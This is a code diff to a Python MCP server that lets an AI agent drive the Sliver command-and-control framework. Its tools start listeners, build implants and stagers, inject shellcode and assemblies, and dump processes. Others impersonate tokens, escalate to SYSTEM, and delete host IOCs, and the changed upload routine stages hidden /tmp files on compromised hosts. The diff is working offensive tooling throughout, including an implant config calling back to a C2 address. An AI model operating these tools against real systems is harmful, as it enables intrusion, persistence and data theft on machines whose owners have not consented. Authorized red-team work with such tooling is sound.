@@ -35,6 +35,19 @@ _client: Optional[sliver.SliverClient] = None
 _config: Optional[sliver.SliverClientConfig] = None
 
 
+import functools
+
+
+def _safe_tool(func):
+    @functools.wraps(func)
+    async def wrapper(*args, **kwargs):
+        try:
+            return await func(*args, **kwargs)
+        except Exception as e:
+            return json.dumps({"error": type(e).__name__, "message": str(e)})
+    return wrapper
+
+
 def _pb_to_dict(pb) -> dict:
     if pb is None:
         return {}
@@ -51,8 +64,12 @@ def _ts(epoch: int) -> str:
 
 async def _get_client() -> sliver.SliverClient:
     global _client, _config
-    if _client is not None and _client.is_connected():
-        return _client
+    if _client is not None:
+        try:
+            if _client.is_connected():
+                return _client
+        except Exception:
+            pass
     _config = sliver.SliverClientConfig.parse_config_file(OPERATOR_CONFIG)
     _client = sliver.SliverClient(_config)
     await _client.connect()
@@ -82,6 +99,19 @@ async def _interact(implant_id: str, implant_type: str):
         return await _interact_beacon(implant_id)
     else:
         raise ValueError("implant_type must be 'session' or 'beacon'")
+
+
+async def _require_wg(implant_id: str, implant_type: str):
+    """Check that the implant uses WireGuard transport. Sliver server crashes on WG RPCs with non-WG implants."""
+    client = await _get_client()
+    if implant_type == "session":
+        sess = await client.session_by_id(implant_id)
+        transport = sess.Transport if sess else ""
+    else:
+        beacon = await client.beacon_by_id(implant_id)
+        transport = beacon.Transport if beacon else ""
+    if "wg" not in transport.lower():
+        raise ValueError(f"WireGuard tools require a WG transport implant. This implant uses '{transport or 'non-WG'}' transport.")
 
 
 async def _resolve_result(result, timeout: int = 0):
@@ -144,6 +174,7 @@ def _format_implant_result(result, binary_fields: dict[str, str] | None = None) 
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def server_version() -> str:
     """Get Sliver server version information."""
     client = await _get_client()
@@ -152,6 +183,7 @@ async def server_version() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def list_operators() -> str:
     """List all operators connected to the Sliver server and their online status."""
     client = await _get_client()
@@ -164,6 +196,7 @@ async def list_operators() -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def list_sessions() -> str:
     """List all active sessions on the Sliver server."""
     client = await _get_client()
@@ -177,6 +210,7 @@ async def list_sessions() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def get_session(session_id: str) -> str:
     """Get detailed information about a specific session.
 
@@ -193,6 +227,7 @@ async def get_session(session_id: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def rename_session(session_id: str, name: str) -> str:
     """Rename a session.
 
@@ -206,6 +241,7 @@ async def rename_session(session_id: str, name: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def kill_session(session_id: str, force: bool = False) -> str:
     """Kill/terminate a session.
 
@@ -223,6 +259,7 @@ async def kill_session(session_id: str, force: bool = False) -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def list_beacons() -> str:
     """List all active beacons on the Sliver server."""
     client = await _get_client()
@@ -236,6 +273,7 @@ async def list_beacons() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def get_beacon(beacon_id: str) -> str:
     """Get detailed information about a specific beacon.
 
@@ -252,6 +290,7 @@ async def get_beacon(beacon_id: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def rename_beacon(beacon_id: str, name: str) -> str:
     """Rename a beacon.
 
@@ -265,6 +304,7 @@ async def rename_beacon(beacon_id: str, name: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def kill_beacon(beacon_id: str) -> str:
     """Remove/kill a beacon from the server.
 
@@ -277,6 +317,7 @@ async def kill_beacon(beacon_id: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def list_beacon_tasks(beacon_id: str) -> str:
     """List all tasks queued/completed for a beacon.
 
@@ -289,6 +330,7 @@ async def list_beacon_tasks(beacon_id: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def get_beacon_task_content(task_id: str) -> str:
     """Get the content/result of a specific beacon task.
 
@@ -301,6 +343,7 @@ async def get_beacon_task_content(task_id: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def cancel_beacon_task(task_id: str) -> str:
     """Cancel a pending beacon task.
 
@@ -318,6 +361,7 @@ async def cancel_beacon_task(task_id: str) -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def list_jobs() -> str:
     """List all active jobs (listeners, etc.) on the Sliver server."""
     client = await _get_client()
@@ -326,6 +370,7 @@ async def list_jobs() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def get_job(job_id: int) -> str:
     """Get information about a specific job.
 
@@ -340,6 +385,7 @@ async def get_job(job_id: int) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def kill_job(job_id: int) -> str:
     """Kill/stop a job (listener, etc.).
 
@@ -347,7 +393,10 @@ async def kill_job(job_id: int) -> str:
         job_id: The numeric job ID to kill.
     """
     client = await _get_client()
-    result = await client.kill_job(job_id)
+    try:
+        result = await client.kill_job(job_id)
+    except Exception as e:
+        return json.dumps({"error": str(e), "job_id": job_id})
     return json.dumps(_pb_to_dict(result), indent=2)
 
 
@@ -356,6 +405,7 @@ async def kill_job(job_id: int) -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def start_mtls_listener(
     host: str = "0.0.0.0", port: int = 8888, persistent: bool = False
 ) -> str:
@@ -372,6 +422,7 @@ async def start_mtls_listener(
 
 
 @mcp.tool()
+@_safe_tool
 async def start_wg_listener(
     tun_ip: str,
     port: int = 53,
@@ -396,6 +447,7 @@ async def start_wg_listener(
 
 
 @mcp.tool()
+@_safe_tool
 async def start_dns_listener(
     domains: list[str],
     host: str = "0.0.0.0",
@@ -423,6 +475,7 @@ async def start_dns_listener(
 
 
 @mcp.tool()
+@_safe_tool
 async def start_http_listener(
     host: str = "0.0.0.0",
     port: int = 80,
@@ -447,6 +500,7 @@ async def start_http_listener(
 
 
 @mcp.tool()
+@_safe_tool
 async def start_https_listener(
     host: str = "0.0.0.0",
     port: int = 443,
@@ -484,6 +538,7 @@ async def start_https_listener(
 
 
 @mcp.tool()
+@_safe_tool
 async def start_tcp_stager_listener(
     host: str, port: int, data_b64: str
 ) -> str:
@@ -500,6 +555,7 @@ async def start_tcp_stager_listener(
 
 
 @mcp.tool()
+@_safe_tool
 async def start_http_stager_listener(
     host: str, port: int, data_b64: str
 ) -> str:
@@ -516,6 +572,7 @@ async def start_http_stager_listener(
 
 
 @mcp.tool()
+@_safe_tool
 async def start_https_stager_listener(
     host: str, port: int, data_b64: str, acme: bool = False
 ) -> str:
@@ -539,16 +596,37 @@ async def start_https_stager_listener(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def generate_implant(config_json: str) -> str:
-    """Generate a new implant binary. The config is a JSON object representing ImplantConfig protobuf fields
-    (e.g. GOOS, GOARCH, Name, C2, Format, ObfuscateSymbols, IsBeacon, etc.).
+    """Generate a new implant binary. The config is a JSON object representing ImplantConfig protobuf fields.
+
+    IMPORTANT field notes:
+    - C2: list of objects. Each C2 entry uses 'Options' (NOT 'URL') for the connection string,
+      e.g. {"Options": "mtls://host:port", "Priority": 0}. The 'URL' field is unused.
+      Supported schemes: mtls://, wg://, http://, https://, dns://
+    - Format: integer enum — SHARED_LIB=0, SHELLCODE=1, EXECUTABLE=2, SERVICE=3, EXTERNAL=4
+    - IsBeacon: true for beacon, false for session
+    - BeaconInterval/BeaconJitter: nanoseconds (e.g. 30000000000 = 30s)
+    - GOOS/GOARCH: target OS/arch (e.g. "linux"/"amd64", "windows"/"amd64")
+
+    Example config:
+    {"IsBeacon":true,"GOOS":"linux","GOARCH":"amd64","Name":"my_beacon",
+     "C2":[{"Options":"mtls://10.0.0.1:8888","Priority":0}],
+     "Format":2,"BeaconInterval":30000000000,"BeaconJitter":5000000000}
 
     Args:
         config_json: JSON string of ImplantConfig fields.
     """
     client = await _get_client()
     from google.protobuf.json_format import ParseDict
-    config = ParseDict(json.loads(config_json), client_pb2.ImplantConfig())
+    cfg = json.loads(config_json)
+    for c2 in cfg.get("C2", []):
+        if c2.get("URL") and not c2.get("Options"):
+            c2["Options"] = c2.pop("URL")
+    if isinstance(cfg.get("Format"), str):
+        fmt_map = {"SHARED_LIB": 0, "SHELLCODE": 1, "EXECUTABLE": 2, "SERVICE": 3, "EXTERNAL": 4}
+        cfg["Format"] = fmt_map.get(cfg["Format"].upper(), 2)
+    config = ParseDict(cfg, client_pb2.ImplantConfig())
     result = await client.generate_implant(config)
     d = _pb_to_dict(result)
     if result.File and result.File.Data:
@@ -557,6 +635,7 @@ async def generate_implant(config_json: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def regenerate_implant(implant_name: str) -> str:
     """Regenerate a previously built implant by name and return it as base64.
 
@@ -573,6 +652,7 @@ async def regenerate_implant(implant_name: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def list_implant_builds() -> str:
     """List all historical implant builds and their configurations."""
     client = await _get_client()
@@ -584,18 +664,26 @@ async def list_implant_builds() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def delete_implant_build(implant_name: str) -> str:
     """Delete a historical implant build by name.
+
+    WARNING: Sliver server may crash if the build does not exist.
+    This tool pre-checks existence before deleting.
 
     Args:
         implant_name: Name of the implant build to delete.
     """
     client = await _get_client()
+    builds = await client.implant_builds()
+    if implant_name not in builds:
+        return json.dumps({"error": "BuildNotFound", "message": f"Build '{implant_name}' does not exist. Available builds: {list(builds.keys())}"})
     await client.delete_implant_build(implant_name)
     return json.dumps({"status": "deleted", "implant_name": implant_name})
 
 
 @mcp.tool()
+@_safe_tool
 async def list_canaries() -> str:
     """List DNS canaries generated during implant builds."""
     client = await _get_client()
@@ -608,6 +696,7 @@ async def list_canaries() -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def list_implant_profiles() -> str:
     """List all implant configuration profiles."""
     client = await _get_client()
@@ -616,23 +705,32 @@ async def list_implant_profiles() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def delete_implant_profile(profile_name: str) -> str:
     """Delete an implant profile by name.
+
+    WARNING: Sliver server crashes if the profile does not exist.
+    This tool pre-checks existence before deleting.
 
     Args:
         profile_name: Name of the profile to delete.
     """
     client = await _get_client()
+    profiles = await client.implant_profiles()
+    if not any(p.Name == profile_name for p in profiles):
+        return json.dumps({"error": "ProfileNotFound", "message": f"Profile '{profile_name}' does not exist. Available profiles: {[p.Name for p in profiles]}"})
     await client.delete_implant_profile(profile_name)
     return json.dumps({"status": "deleted", "profile_name": profile_name})
 
 
 @mcp.tool()
+@_safe_tool
 async def save_implant_profile(profile_json: str) -> str:
     """Save an implant configuration profile. The JSON should contain 'Name' and 'Config' fields.
+    Note: may fail with 'invalid UTF-8' due to sliver-py/server protobuf version mismatch.
 
     Args:
-        profile_json: JSON string of ImplantProfile fields.
+        profile_json: JSON string with 'Name' and 'Config' (an ImplantConfig object).
     """
     client = await _get_client()
     from google.protobuf.json_format import ParseDict
@@ -646,6 +744,7 @@ async def save_implant_profile(profile_json: str) -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def generate_wg_client_config() -> str:
     """Generate a new WireGuard client configuration."""
     client = await _get_client()
@@ -654,6 +753,7 @@ async def generate_wg_client_config() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def generate_unique_wg_ip() -> str:
     """Generate a unique IP address for WireGuard."""
     client = await _get_client()
@@ -666,6 +766,7 @@ async def generate_unique_wg_ip() -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def generate_msf_stager(
     arch: str, format: str, host: str, port: int, os_target: str,
     protocol: str = "TCP", badchars: list[str] | None = None,
@@ -695,17 +796,24 @@ async def generate_msf_stager(
 
 
 @mcp.tool()
+@_safe_tool
 async def generate_shellcode(data_b64: str, function_name: str, arguments: str = "") -> str:
     """Generate Donut shellcode from a DLL.
 
+    WARNING: Sliver server crashes if the input is not a valid PE/DLL binary.
+    This tool validates the PE header before sending.
+
     Args:
-        data_b64: Base64-encoded DLL data.
+        data_b64: Base64-encoded DLL data (must be a valid PE binary).
         function_name: Function to call in the DLL.
         arguments: Arguments to pass to the function.
     """
+    raw = base64.b64decode(data_b64)
+    if len(raw) < 64 or raw[:2] != b"MZ":
+        return json.dumps({"error": "InvalidPE", "message": "Data does not appear to be a valid PE/DLL binary (missing MZ header). Sliver server will crash on invalid input."})
     client = await _get_client()
     result = await client.shellcode(
-        data=base64.b64decode(data_b64), function_name=function_name, arguments=arguments
+        data=raw, function_name=function_name, arguments=arguments
     )
     d = _pb_to_dict(result)
     if result.Data:
@@ -714,6 +822,7 @@ async def generate_shellcode(data_b64: str, function_name: str, arguments: str =
 
 
 @mcp.tool()
+@_safe_tool
 async def get_compiler_info() -> str:
     """Get information about the server's compiler configuration."""
     client = await _get_client()
@@ -722,6 +831,7 @@ async def get_compiler_info() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def list_shellcode_encoders() -> str:
     """List available shellcode encoders."""
     client = await _get_client()
@@ -734,6 +844,7 @@ async def list_shellcode_encoders() -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def list_websites() -> str:
     """List all websites hosted by the Sliver server."""
     client = await _get_client()
@@ -742,8 +853,9 @@ async def list_websites() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def get_website(name: str) -> str:
-    """Get detailed information about a specific website.
+    """Get detailed information about a specific website. Returns NOT_FOUND if the website does not exist.
 
     Args:
         name: Website name.
@@ -754,6 +866,7 @@ async def get_website(name: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def remove_website(name: str) -> str:
     """Remove a website and all its content.
 
@@ -766,13 +879,14 @@ async def remove_website(name: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def add_website_content(
     name: str, web_path: str, content_type: str, content_b64: str
 ) -> str:
-    """Add content to a website.
+    """Add content to a website. The website must already exist on the server (create via Sliver console 'websites create' or an HTTP/HTTPS listener).
 
     Args:
-        name: Website name.
+        name: Website name (must already exist on the server).
         web_path: URL path to bind the content to (e.g. /index.html).
         content_type: HTTP Content-Type header value.
         content_b64: Base64-encoded content.
@@ -786,13 +900,14 @@ async def add_website_content(
 
 
 @mcp.tool()
+@_safe_tool
 async def update_website_content(
     name: str, web_path: str, content_type: str, content_b64: str
 ) -> str:
-    """Update existing content on a website.
+    """Update existing content on a website. The website must already exist on the server.
 
     Args:
-        name: Website name.
+        name: Website name (must already exist on the server).
         web_path: URL path of the content to update.
         content_type: HTTP Content-Type header value.
         content_b64: Base64-encoded new content.
@@ -806,6 +921,7 @@ async def update_website_content(
 
 
 @mcp.tool()
+@_safe_tool
 async def remove_website_content(name: str, paths: list[str]) -> str:
     """Remove content from a website.
 
@@ -823,6 +939,7 @@ async def remove_website_content(name: str, paths: list[str]) -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def list_hosts() -> str:
     """List all hosts tracked by the Sliver server."""
     client = await _get_client()
@@ -831,6 +948,7 @@ async def list_hosts() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def get_host(host_id: str) -> str:
     """Get detailed information about a tracked host including IOCs.
 
@@ -843,6 +961,7 @@ async def get_host(host_id: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def remove_host(host_id: str) -> str:
     """Remove a tracked host.
 
@@ -855,6 +974,7 @@ async def remove_host(host_id: str) -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def remove_host_ioc(ioc_id: str) -> str:
     """Remove a specific IOC from a host.
 
@@ -871,6 +991,7 @@ async def remove_host_ioc(ioc_id: str) -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def list_loot() -> str:
     """List all loot stored on the Sliver server."""
     client = await _get_client()
@@ -879,6 +1000,7 @@ async def list_loot() -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def add_loot(
     name: str, loot_type: int = 1, credential_type: int = 0,
     file_type: int = 0, file_name: str = "", data_b64: str = "",
@@ -896,6 +1018,7 @@ async def add_loot(
     client = await _get_client()
     loot = client_pb2.Loot(
         Name=name, Type=loot_type, CredentialType=credential_type,
+        FileType=file_type,
     )
     if file_name:
         loot.File.Name = file_name
@@ -906,6 +1029,7 @@ async def add_loot(
 
 
 @mcp.tool()
+@_safe_tool
 async def remove_loot(loot_id: str) -> str:
     """Remove loot from the server.
 
@@ -913,11 +1037,12 @@ async def remove_loot(loot_id: str) -> str:
         loot_id: The loot ID to remove.
     """
     client = await _get_client()
-    await client._stub.LootRm(client_pb2.Loot(ID=loot_id))
+    await client._stub.LootRm(client_pb2.Loot(LootID=loot_id))
     return json.dumps({"status": "removed", "loot_id": loot_id})
 
 
 @mcp.tool()
+@_safe_tool
 async def get_loot_content(loot_id: str) -> str:
     """Get the content of a specific loot entry.
 
@@ -925,7 +1050,7 @@ async def get_loot_content(loot_id: str) -> str:
         loot_id: The loot ID to retrieve.
     """
     client = await _get_client()
-    result = await client._stub.LootContent(client_pb2.Loot(ID=loot_id))
+    result = await client._stub.LootContent(client_pb2.Loot(LootID=loot_id))
     d = _pb_to_dict(result)
     if result.File and result.File.Data:
         d["File"]["Data"] = base64.b64encode(result.File.Data).decode()
@@ -937,14 +1062,16 @@ async def get_loot_content(loot_id: str) -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def monitor_start() -> str:
-    """Start the monitoring subsystem (watches for new threats against implants)."""
+    """Start the Watchtower monitoring subsystem (watches for new threats against implants). Requires Watchtower provider credentials configured on the server; returns an error if not set up."""
     client = await _get_client()
     result = await client._stub.MonitorStart(common_pb2.Empty())
     return json.dumps(_pb_to_dict(result), indent=2)
 
 
 @mcp.tool()
+@_safe_tool
 async def monitor_stop() -> str:
     """Stop the monitoring subsystem."""
     client = await _get_client()
@@ -957,15 +1084,16 @@ async def monitor_stop() -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_ls(
-    implant_id: str, implant_type: str = "session", remote_path: str = "."
+    implant_id: str, remote_path: str = ".", implant_type: str = "session"
 ) -> str:
     """List directory contents on the implant's host.
 
     Args:
         implant_id: Session or beacon ID.
-        implant_type: 'session' or 'beacon'.
         remote_path: Path to list (default: current directory).
+        implant_type: 'session' or 'beacon'.
     """
     interactive = await _interact(implant_id, implant_type)
     result = await interactive.ls(remote_path)
@@ -973,6 +1101,7 @@ async def implant_ls(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_cd(implant_id: str, remote_path: str, implant_type: str = "session") -> str:
     """Change the implant's working directory.
 
@@ -987,6 +1116,7 @@ async def implant_cd(implant_id: str, remote_path: str, implant_type: str = "ses
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_pwd(implant_id: str, implant_type: str = "session") -> str:
     """Get the implant's current working directory.
 
@@ -1000,6 +1130,7 @@ async def implant_pwd(implant_id: str, implant_type: str = "session") -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_mkdir(
     implant_id: str, remote_path: str, implant_type: str = "session"
 ) -> str:
@@ -1016,6 +1147,7 @@ async def implant_mkdir(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_rm(
     implant_id: str, remote_path: str, implant_type: str = "session",
     recursive: bool = False, force: bool = False,
@@ -1035,6 +1167,7 @@ async def implant_rm(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_download(
     implant_id: str, remote_path: str, implant_type: str = "session",
     recurse: bool = False,
@@ -1053,11 +1186,18 @@ async def implant_download(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_upload(
     implant_id: str, remote_path: str, data_b64: str,
     implant_type: str = "session", is_ioc: bool = False,
+    overwrite: bool = True, chunk_size: int = 786432,
 ) -> str:
-    """Upload data to a file on the implant's host.
+    """Upload data to a file on the implant's host. Automatically chunks large files
+    (>chunk_size bytes) to avoid gRPC DEADLINE_EXCEEDED errors, and deletes existing
+    files before upload to avoid FAILED_PRECONDITION errors.
+
+    Chunked upload (sessions only): splits into temp chunks, uploads each with a delay,
+    then reassembles on the target with cat and cleans up chunks.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1065,13 +1205,54 @@ async def implant_upload(
         data_b64: Base64-encoded data to upload.
         implant_type: 'session' or 'beacon'.
         is_ioc: Mark as indicator of compromise.
+        overwrite: Delete existing file before upload (default True).
+        chunk_size: Max bytes per chunk (default 768KB). Only used for sessions.
     """
     interactive = await _interact(implant_id, implant_type)
-    result = await interactive.upload(remote_path, base64.b64decode(data_b64), is_ioc=is_ioc)
-    return json.dumps(_pb_to_dict(result), indent=2)
+    raw = base64.b64decode(data_b64)
+
+    if overwrite:
+        try:
+            await interactive.execute("/bin/rm", ["-f", remote_path], True)
+        except Exception:
+            pass
+
+    if len(raw) <= chunk_size or implant_type == "beacon":
+        result = await interactive.upload(remote_path, raw, is_ioc=is_ioc)
+        return _format_implant_result(result)
+
+    import os, hashlib
+    chunks = [raw[i:i + chunk_size] for i in range(0, len(raw), chunk_size)]
+    tag = hashlib.md5(remote_path.encode()).hexdigest()[:8]
+    prefix = f"/tmp/.xfr_{tag}_"
+    results = []
+
+    try:
+        await interactive.execute("/bin/rm", ["-f"] + [f"{prefix}{i:04d}" for i in range(len(chunks))], True)
+    except Exception:
+        pass
+
+    for i, chunk in enumerate(chunks):
+        chunk_path = f"{prefix}{i:04d}"
+        result = await interactive.upload(chunk_path, chunk, is_ioc=False)
+        results.append({"chunk": i, "path": chunk_path, "size": len(chunk), "status": "ok"})
+        if i < len(chunks) - 1:
+            await asyncio.sleep(2)
+
+    reassemble_cmd = f'cat {prefix}* > "{remote_path}" && rm -f {prefix}*'
+    await interactive.execute("/bin/sh", ["-c", reassemble_cmd], True)
+
+    return json.dumps({
+        "status": "uploaded",
+        "remote_path": remote_path,
+        "total_size": len(raw),
+        "chunks": len(chunks),
+        "chunk_details": results,
+    }, indent=2)
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_mv(
     implant_id: str, src: str, dst: str, implant_type: str = "session"
 ) -> str:
@@ -1095,6 +1276,7 @@ async def implant_mv(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_ps(implant_id: str, implant_type: str = "session") -> str:
     """List processes on the implant's host.
 
@@ -1108,6 +1290,7 @@ async def implant_ps(implant_id: str, implant_type: str = "session") -> str:
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_terminate(
     implant_id: str, pid: int, implant_type: str = "session", force: bool = False,
 ) -> str:
@@ -1125,6 +1308,7 @@ async def implant_terminate(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_process_dump(
     implant_id: str, pid: int, implant_type: str = "session"
 ) -> str:
@@ -1145,6 +1329,7 @@ async def implant_process_dump(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_ifconfig(implant_id: str, implant_type: str = "session") -> str:
     """Get network interface configuration from the implant's host.
 
@@ -1158,6 +1343,7 @@ async def implant_ifconfig(implant_id: str, implant_type: str = "session") -> st
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_netstat(
     implant_id: str, implant_type: str = "session",
     tcp: bool = True, udp: bool = True, ipv4: bool = True,
@@ -1180,6 +1366,7 @@ async def implant_netstat(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_ping(implant_id: str, implant_type: str = "session") -> str:
     """Send a round-trip ping to the implant (not ICMP, uses the C2 channel).
 
@@ -1197,6 +1384,7 @@ async def implant_ping(implant_id: str, implant_type: str = "session") -> str:
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_execute(
     implant_id: str, exe: str, args: list[str] | None = None,
     implant_type: str = "session", output: bool = True,
@@ -1216,6 +1404,7 @@ async def implant_execute(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_execute_shellcode(
     implant_id: str, data_b64: str, rwx: bool, pid: int,
     implant_type: str = "session", encoder: str = "",
@@ -1238,13 +1427,14 @@ async def implant_execute_shellcode(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_execute_assembly(
     implant_id: str, assembly_b64: str, arguments: str = "",
     process: str = "", is_dll: bool = False, arch: str = "x64",
     class_name: str = "", method: str = "", app_domain: str = "",
     implant_type: str = "session",
 ) -> str:
-    """Execute a .NET assembly in-memory on the implant.
+    """Execute a .NET assembly in-memory on the implant (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1268,6 +1458,7 @@ async def implant_execute_assembly(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_sideload(
     implant_id: str, data_b64: str, process_name: str,
     arguments: str = "", entry_point: str = "",
@@ -1293,12 +1484,13 @@ async def implant_sideload(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_spawn_dll(
     implant_id: str, data_b64: str, process_name: str,
     arguments: str = "", entry_point: str = "",
     kill: bool = False, implant_type: str = "session",
 ) -> str:
-    """Spawn a DLL from memory on Windows.
+    """Spawn a DLL from memory (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1318,6 +1510,7 @@ async def implant_spawn_dll(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_msf(
     implant_id: str, payload: str, lhost: str, lport: int,
     encoder: str = "", iterations: int = 1,
@@ -1343,6 +1536,7 @@ async def implant_msf(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_msf_remote(
     implant_id: str, payload: str, lhost: str, lport: int,
     pid: int, encoder: str = "", iterations: int = 1,
@@ -1369,11 +1563,12 @@ async def implant_msf_remote(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_migrate(
     implant_id: str, pid: int, config_json: str,
     implant_type: str = "session",
 ) -> str:
-    """Migrate the implant to another process.
+    """Migrate the implant to another process (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1389,11 +1584,12 @@ async def implant_migrate(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_run_as(
     implant_id: str, username: str, process_name: str,
     args: str = "", implant_type: str = "session",
 ) -> str:
-    """Run a command as another user on the implant's host.
+    """Run a command as another user (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1412,10 +1608,11 @@ async def implant_run_as(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_impersonate(
     implant_id: str, username: str, implant_type: str = "session"
 ) -> str:
-    """Impersonate a user using tokens (Windows only).
+    """Impersonate a user using tokens (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1428,8 +1625,9 @@ async def implant_impersonate(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_revert_to_self(implant_id: str, implant_type: str = "session") -> str:
-    """Revert from impersonation context (Windows only).
+    """Revert from impersonation context (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1441,11 +1639,12 @@ async def implant_revert_to_self(implant_id: str, implant_type: str = "session")
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_make_token(
     implant_id: str, username: str, password: str, domain: str = "",
     implant_type: str = "session",
 ) -> str:
-    """Create a Windows token from credentials (Windows only).
+    """Create a Windows token from credentials (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1460,11 +1659,12 @@ async def implant_make_token(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_get_system(
     implant_id: str, hosting_process: str, config_json: str,
     implant_type: str = "session",
 ) -> str:
-    """Attempt to escalate to SYSTEM (Windows only).
+    """Attempt to escalate to SYSTEM (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1480,8 +1680,9 @@ async def implant_get_system(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_get_privs(implant_id: str, implant_type: str = "session") -> str:
-    """Get current token privileges (Windows only).
+    """Get current token privileges (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1496,8 +1697,9 @@ async def implant_get_privs(implant_id: str, implant_type: str = "session") -> s
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_current_token_owner(implant_id: str, implant_type: str = "session") -> str:
-    """Get the current token owner (Windows only).
+    """Get the current token owner (Windows only). Returns UNIMPLEMENTED on Linux/macOS targets.
 
     Args:
         implant_id: Session or beacon ID.
@@ -1516,6 +1718,7 @@ async def implant_current_token_owner(implant_id: str, implant_type: str = "sess
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
 async def implant_get_env(
     implant_id: str, name: str = "", implant_type: str = "session"
 ) -> str:
@@ -1532,6 +1735,7 @@ async def implant_get_env(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_set_env(
     implant_id: str, key: str, value: str, implant_type: str = "session"
 ) -> str:
@@ -1549,6 +1753,7 @@ async def implant_set_env(
 
 
 @mcp.tool()
+@_safe_tool
 async def implant_unset_env(
     implant_id: str, key: str, implant_type: str = "session"
 ) -> str:
@@ -1569,6 +1774,7 @@ async def implant_unset_env(
 # ═══════════════════════════════════════════════════════════════════════
 
 @mcp.tool()
+@_safe_tool
